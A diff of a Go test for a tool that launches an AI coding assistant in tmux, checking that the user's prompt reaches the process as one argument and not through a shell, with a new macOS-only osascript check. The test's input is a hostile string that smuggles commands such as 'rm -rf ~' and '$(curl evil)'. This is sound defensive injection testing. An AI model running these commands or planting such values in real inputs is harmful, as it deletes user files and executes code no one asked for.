@@ -94,18 +94,26 @@ func TestLaunchPassesThePromptAsOneArgumentAndNeverThroughAShell(t *testing.T) {
 	f := &fake{}
 	l := newTest(f)
 	dir := t.TempDir()
+	darwin := runtime.GOOS == "darwin"
 	hostile := `fix it"; rm -rf ~; $(curl evil) ` + "`id`" + ` 'x' && echo`
 	res, err := l.Launch(context.Background(), Request{Tool: "claudecode", Cwd: dir, Prompt: "  " + hostile + "  ", OpenTerminal: true})
 	if err != nil {
 		t.Fatal(err)
 	}
-	if !regexp.MustCompile(`^vigil-claude-[0-9a-f]{6}$`).MatchString(res.TmuxSession) || res.AttachCommand != "tmux attach -t "+res.TmuxSession || !res.TerminalOpened {
+	if !regexp.MustCompile(`^vigil-claude-[0-9a-f]{6}$`).MatchString(res.TmuxSession) || res.AttachCommand != "tmux attach -t "+res.TmuxSession || res.TerminalOpened != darwin {
 		t.Fatalf("result = %+v", res)
 	}
 	tm := f.last("/tmux")
 	want := []string{"new-session", "-d", "-s", res.TmuxSession, "-c", dir, "--", "/bin/zsh", "-lic", `exec "$0" "$@"`, "/Users/dev/.local/bin/claude", hostile}
 	if tm == nil || tm.name != "/opt/homebrew/bin/tmux" || strings.Join(tm.args, "\x00") != strings.Join(want, "\x00") {
 		t.Fatalf("tmux call = %+v\nwant args %q", tm, want)
+	}
+	// Opening a Terminal window goes through osascript, which exists only on macOS.
+	if !darwin {
+		if f.last("osascript") != nil {
+			t.Fatal("osascript must not run outside macOS")
+		}
+		return
 	}
 	osa := f.last("osascript")
 	if osa == nil || strings.Contains(strings.Join(osa.args, " "), "rm -rf") || strings.Contains(strings.Join(osa.args, " "), dir) {
